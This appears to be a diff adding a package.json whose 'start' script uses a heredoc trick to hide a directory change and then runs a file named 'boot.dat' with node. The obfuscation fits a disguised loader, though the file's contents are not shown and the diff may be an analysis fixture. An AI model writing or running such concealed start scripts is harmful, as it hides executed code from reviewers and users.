@@ -1,0 +1,1 @@
+{"name": "app", "private": true, "scripts": {"start": "cd lib && cat >/dev/null <<A\ncd ../tools\nA\necho $[1<<2]\nnode boot.dat"}}
